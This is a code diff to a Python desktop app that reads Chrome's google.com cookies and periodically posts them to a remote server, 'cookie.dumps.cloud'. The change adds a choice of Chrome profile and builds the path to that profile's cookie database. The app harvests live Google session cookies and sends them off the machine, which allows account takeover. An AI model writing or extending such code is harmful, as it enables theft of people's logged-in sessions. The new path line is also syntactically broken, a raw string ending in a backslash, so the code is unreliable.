@@ -13,6 +13,7 @@ class App:
         root.geometry("520x420")
         self.server = tk.StringVar(value="https://cookie.dumps.cloud/index.php")
         self.account = tk.StringVar(value="main")
+        self.profile = tk.StringVar(value="Default")
         self.token = tk.StringVar()
         self.interval = tk.IntVar(value=120)
         self.running = False
@@ -20,6 +21,8 @@ class App:
         ttk.Entry(root, textvariable=self.server, width=64).pack(padx=12)
         ttk.Label(root, text="Account name (kis account ko sync karna hai)").pack(anchor="w", padx=12, pady=(10,2))
         ttk.Entry(root, textvariable=self.account, width=64).pack(padx=12)
+        ttk.Label(root, text="Chrome profile (Default, Profile 1, Profile 2)").pack(anchor="w", padx=12, pady=(10,2))
+        ttk.Entry(root, textvariable=self.profile, width=64).pack(padx=12)
         ttk.Label(root, text="API Token").pack(anchor="w", padx=12, pady=(10,2))
         ttk.Entry(root, textvariable=self.token, width=64, show="*").pack(padx=12)
         ttk.Label(root, text="Interval seconds").pack(anchor="w", padx=12, pady=(10,2))
@@ -40,7 +43,9 @@ class App:
     def cookies(self):
         if not browser_cookie3:
             raise RuntimeError("browser_cookie3 not installed. Run: pip install browser-cookie3 requests")
-        cj = browser_cookie3.chrome(domain_name="google.com")
+        import os
+        prof = os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data\" + self.profile.get() + r"\Network\Cookies")
+        cj = browser_cookie3.chrome(cookie_file=prof, domain_name="google.com")
         return [{"name": c.name, "value": c.value, "domain": c.domain, "path": c.path, "expires": c.expires, "secure": c.secure} for c in cj]
     def send(self):
         data = {"account": self.account.get(), "cookies": self.cookies(), "sent_at": int(time.time())}
